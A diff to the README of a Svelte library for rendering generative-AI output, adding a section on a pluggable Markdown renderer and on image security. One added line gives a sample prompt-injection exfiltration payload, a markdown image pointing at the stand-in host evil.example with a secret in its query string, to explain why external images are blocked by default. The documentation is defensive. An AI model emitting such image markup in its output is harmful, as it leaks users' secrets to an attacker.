@@ -84,7 +84,7 @@ Import `svelte-genui/styles` (or only `svelte-genui/themes/<name>.css`) and pick
 }
 ```
 
-### Pluggable Markdown Renderer
+### Pluggable Markdown Renderer & Image Security
 Swap the built-in Markdown parser with your own (e.g. `marked` + `DOMPurify`, or a custom Svelte component) via `renderMarkdown` or `markdownComponent` — automatically inherited by top-level prose, `Callout`, and `Tabs`:
 
 ```svelte
@@ -93,6 +93,13 @@ Swap the built-in Markdown parser with your own (e.g. `marked` + `DOMPurify`, or
   renderMarkdown={(src) => mySafeMarkedRenderer(src)}
 />
 <!-- or pass markdownComponent={MyCustomMarkdownComponent} -->
+```
+
+To protect against LLM prompt-injection data exfiltration (`![pixel](https://evil.example/log?secret=...)`), the built-in Markdown renderer **blocks external `<img>` rendering by default** (`allowImages = false`), rendering image alt text cleanly instead. Opt in per renderer/provider only when needed:
+
+```svelte
+<!-- Allow trusted hostnames only (or pass true / (url) => boolean) -->
+<GenUIRenderer content={msg} allowImages={['cdn.example.com']} />
 ```
 
 ### Tier 2 — Unstyled + Slot Classes
